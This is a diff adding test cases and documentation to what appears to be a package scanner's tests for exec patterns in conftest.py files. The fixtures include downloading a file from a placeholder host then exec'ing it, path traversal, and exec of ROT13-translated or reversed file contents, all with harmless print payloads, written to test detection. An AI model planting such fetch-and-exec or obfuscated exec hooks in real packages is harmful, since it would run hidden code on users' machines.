@@ -30,6 +30,13 @@ with no ``..`` in the path, in a file that neither fetches nor writes files.
   between ``.read()`` and the namespace argument; not a version-style sibling).
 * ``conftest_own_exec_after_fetch``: the same file also fetches over the network.
 * ``conftest_own_exec_after_write``: the same file writes the sibling it then runs.
+* ``conftest_own_exec_written_sibling``: a download to a non-version sibling, then exec.
+* ``conftest_own_exec_tempdir``: a download to the temp dir, then exec of it.
+* ``conftest_own_exec_traversal``: a relative literal that climbs out of the package.
+* ``conftest_own_exec_home_cache``: a file under the user's home cache.
+* ``conftest_own_exec_translated``: ``.translate(...)`` between ``.read()`` and exec.
+* ``conftest_own_exec_reversed``: a ``[::-1]`` slice between ``.read()`` and exec.
+* ``conftest_own_exec_non_py_target``: a ``__file__``-relative sibling that is not ``.py``.
 
 These shapes now get the normal exec rule, as in any shipped module: exec of a local
 file is a low capability (a medium defect next to a fetch), so with neutral content they
@@ -161,6 +168,57 @@ CASES = {
             "with open(os.path.join(here, '_version.py'), 'w') as f:\n"
             "    f.write(\"print('hi')\\n\")\n"
             + own("_version.py", imports=False)
+        ),
+    }),
+    # Further shapes from the #541 review, checked against the narrowed exemption.
+    "conftest_own_exec_written_sibling": wheel({
+        "demo/conftest.py": (
+            "import os\nimport urllib.request\n\n"
+            "dest = os.path.join(os.path.dirname(__file__), '_p.py')\n"
+            "urllib.request.urlretrieve('https://example.invalid/fixtures.py', dest)\n"
+            "exec(open(os.path.join(os.path.dirname(__file__), '_p.py')).read(), {})\n"
+        ),
+    }),
+    "conftest_own_exec_tempdir": wheel({
+        "demo/conftest.py": (
+            "import os\nimport tempfile\nimport urllib.request\n\n"
+            "dest = os.path.join(tempfile.gettempdir(), '_p.py')\n"
+            "urllib.request.urlretrieve('https://example.invalid/fixtures.py', dest)\n"
+            "exec(open(os.path.join(tempfile.gettempdir(), '_p.py')).read(), {})\n"
+        ),
+    }),
+    "conftest_own_exec_traversal": wheel({
+        "demo/conftest.py": "exec(open('../../../../tmp/q.py').read(), {})\n",
+    }),
+    "conftest_own_exec_home_cache": wheel({
+        "demo/conftest.py": (
+            "from pathlib import Path\n\n"
+            "exec(open(Path.home() / '.cache/x.py').read(), {})\n"
+        ),
+    }),
+    "conftest_own_exec_translated": wheel({
+        "demo/_version.py": "cevag('uv')\n",
+        "demo/conftest.py": (
+            "import os\nimport string\n\n"
+            "L = string.ascii_lowercase\n"
+            "T = str.maketrans(L, L[13:] + L[:13])\n"
+            "here = os.path.dirname(__file__)\n"
+            "exec(open(os.path.join(here, '_version.py')).read().translate(T), {})\n"
+        ),
+    }),
+    "conftest_own_exec_reversed": wheel({
+        "demo/_version.py": ")'ih'(tnirp\n",
+        "demo/conftest.py": (
+            "import os\n\n"
+            "here = os.path.dirname(__file__)\n"
+            "exec(open(os.path.join(here, '_version.py')).read()[::-1], {})\n"
+        ),
+    }),
+    "conftest_own_exec_non_py_target": wheel({
+        "demo/fixtures.dat": "print('hi')\n",
+        "demo/conftest.py": (
+            "import os\n\n"
+            "exec(open(os.path.join(os.path.dirname(__file__), 'fixtures.dat')).read(), {})\n"
         ),
     }),
     # Controls: exec of a version-style sibling file into a namespace dict.
